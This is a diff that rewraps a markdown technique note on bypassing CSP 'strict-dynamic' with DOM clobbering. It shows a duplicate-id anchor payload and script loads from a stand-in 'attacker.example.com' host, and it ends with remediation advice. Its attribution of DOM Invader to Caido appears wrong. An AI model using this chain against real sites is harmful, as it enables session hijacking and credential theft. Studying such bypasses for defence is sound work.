@@ -2,11 +2,17 @@
 
 ## Overview
 
-DOM clobbering bypasses CSP `strict-dynamic` by exploiting gadgets in nonced scripts using clobberable properties to set `script.src`. `strict-dynamic` → scripts dynamically loaded by nonced script auto-trusted. If nonced script reads from DOM (`ehy.codeBasePath`) to construct script URL, attacker with HTML injection clobbers that property → redirects script load to attacker URL.
+DOM clobbering bypasses CSP `strict-dynamic` by exploiting gadgets in nonced
+scripts using clobberable properties to set `script.src`. `strict-dynamic` →
+scripts dynamically loaded by nonced script auto-trusted. If nonced script reads
+from DOM (`ehy.codeBasePath`) to construct script URL, attacker with HTML
+injection clobbers that property → redirects script load to attacker URL.
 
-No `<script>` injection, no nonce, no `unsafe-inline`, no `unsafe-eval` — only HTML injection + gadget in existing nonced script.
+No `<script>` injection, no nonce, no `unsafe-inline`, no `unsafe-eval` — only
+HTML injection + gadget in existing nonced script.
 
-**Severity:** P2 — CSP bypass enabling arbitrary script execution; equivalent to stored XSS when chained with persistent HTML injection.
+**Severity:** P2 — CSP bypass enabling arbitrary script execution; equivalent to
+stored XSS when chained with persistent HTML injection.
 
 ---
 
@@ -60,13 +66,16 @@ Look for: `script-src 'strict-dynamic' 'nonce-...'`.
 1. Enable DOM Invader → enable DOM clobbering detection
 2. Reload — canaries injected, sinks monitored
 3. Look for `script.src` sink containing `domclobbering` prefix
-4. Sink value reveals property names: `domclobbering_ehy_codeBasePath_<canary>` → gadget is `window.ehy.codeBasePath`
+4. Sink value reveals property names: `domclobbering_ehy_codeBasePath_<canary>`
+   → gadget is `window.ehy.codeBasePath`
 
-**Manual:** Review all nonce-loaded scripts; search for property lookups in `script.src` assignments.
+**Manual:** Review all nonce-loaded scripts; search for property lookups in
+`script.src` assignments.
 
 ### Step 4 — DOM Clobbering Primitives
 
-Two elements with same `id` → `HTMLCollection`; `name` on second element accessible via `collection.name`:
+Two elements with same `id` → `HTMLCollection`; `name` on second element
+accessible via `collection.name`:
 
 ```html
 <a id=x><a id=x name=y href="VALUE">
@@ -109,8 +118,10 @@ script.src = "//attacker.example.com/xss/xss.js?" + "/utils.js"
 ### Why CSP Trusts Injected Script
 
 1. Parent script has valid nonce → `strict-dynamic` trusts it
-2. Parent generates child `<script src="attacker.example.com/xss.js">` dynamically
-3. `strict-dynamic` propagates trust from nonce-bearing parent to dynamically-created scripts
+2. Parent generates child `<script src="attacker.example.com/xss.js">`
+   dynamically
+3. `strict-dynamic` propagates trust from nonce-bearing parent to
+   dynamically-created scripts
 4. Child executes without own nonce
 
 ---
@@ -136,17 +147,26 @@ script.src = "//attacker.example.com/xss/xss.js?" + "/utils.js"
 5. Browser fetches + executes attacker script under page origin
 6. CSP bypassed — no nonce, no `unsafe-inline`, no `unsafe-eval`
 
-**Impact:** Full arbitrary JS on target origin. Enables session hijacking, credential theft, CSRF.
+**Impact:** Full arbitrary JS on target origin. Enables session hijacking,
+credential theft, CSRF.
 
 ---
 
 ## Key Takeaways
 
-- `strict-dynamic` doesn't protect against DOM clobbering — expands attack surface by trusting dynamically created scripts
-- Gadget lives in nonced script, not attacker content — attacker only needs to influence property value
-- DOM Invader (Caido) automates clobberable sink detection; manual review of nonced scripts = fallback
-- `data:` variant needs CSP to not restrict `data:` in `script-src`; HTTP `?` trick more universally reliable
-- Only specific HTML elements support clobbering: `<a>`, `<form>`, `<img>`, `<output>`, `<embed>`
-- Same `id` dual anchors → `HTMLCollection`; `name` on second provides nested property
-- DOM Invader clobbering detection may break target site — test on specific pages
-- Remediation: avoid reading DOM properties to construct script URLs; use `trusted-types` to lock down script URL assignment
+- `strict-dynamic` doesn't protect against DOM clobbering — expands attack
+  surface by trusting dynamically created scripts
+- Gadget lives in nonced script, not attacker content — attacker only needs to
+  influence property value
+- DOM Invader (Caido) automates clobberable sink detection; manual review of
+  nonced scripts = fallback
+- `data:` variant needs CSP to not restrict `data:` in `script-src`; HTTP `?`
+  trick more universally reliable
+- Only specific HTML elements support clobbering: `<a>`, `<form>`, `<img>`,
+  `<output>`, `<embed>`
+- Same `id` dual anchors → `HTMLCollection`; `name` on second provides nested
+  property
+- DOM Invader clobbering detection may break target site — test on specific
+  pages
+- Remediation: avoid reading DOM properties to construct script URLs; use
+  `trusted-types` to lock down script URL assignment
